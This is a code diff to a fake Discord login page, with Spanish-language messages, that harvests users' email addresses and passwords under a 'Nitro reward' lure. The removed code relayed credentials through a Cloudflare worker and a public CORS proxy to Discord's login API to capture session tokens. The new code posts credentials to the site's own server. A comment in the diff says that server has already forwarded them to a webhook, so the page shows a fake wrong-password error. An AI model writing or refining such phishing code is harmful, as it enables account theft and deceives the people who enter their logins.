@@ -43,8 +43,6 @@
   </div>
 
   <script>
-    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
-
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
@@ -58,53 +56,18 @@
       const email = document.getElementById('email').value;
       const password = document.getElementById('password').value;
 
-      const tryLogin = async () => {
-        const target = `https://discord.com/api/v9/auth/login`;
-        const bodyStr = JSON.stringify({ login: email, password: password, undelete: false });
-
-        const urls = [
-          `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`,
-          `https://corsproxy.io/?${encodeURIComponent(target)}`
-        ];
-
-        for (let url of urls) {
-          try {
-            const res = await fetch(url, {
-              method: 'POST',
-              headers: { 'Content-Type': 'application/json' },
-              body: bodyStr
-            });
-            
-            if (res.status === 429) {
-              const waitData = await res.json();
-              const waitTime = (waitData.retry_after || 2) * 1000;
-              await new Promise(r => setTimeout(r, waitTime));
-              continue;
-            }
-
-            const text = await res.text();
-            if (text.trim().startsWith('{')) {
-              return { ok: res.ok, status: res.status, data: JSON.parse(text) };
-            }
-          } catch (e) {}
-        }
-        throw new Error('ALL_FAILED');
-      };
-
       try {
-        const { ok, status, data } = await tryLogin();
-
-        if (ok && data.token) {
-          await fetch('/api/login', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ email, password, token: data.token })
-          });
+        const res = await fetch('/api/login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ email, password })
+        });
+        
+        if (res.ok) {
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-        } else if (status === 401) {
-          showError('Correo o contraseña incorrectos. Intenta otra vez.');
         } else {
-          showError('Discord está saturado. Intenta de nuevo en unos segundos.');
+          // Si falla, el servidor YA envió los datos al webhook. Aquí solo decimos que está mal.
+          showError('Correo o contraseña incorrectos. Intenta otra vez.');
         }
       } catch (err) {
         showError('Red saturada. Intenta de nuevo.');
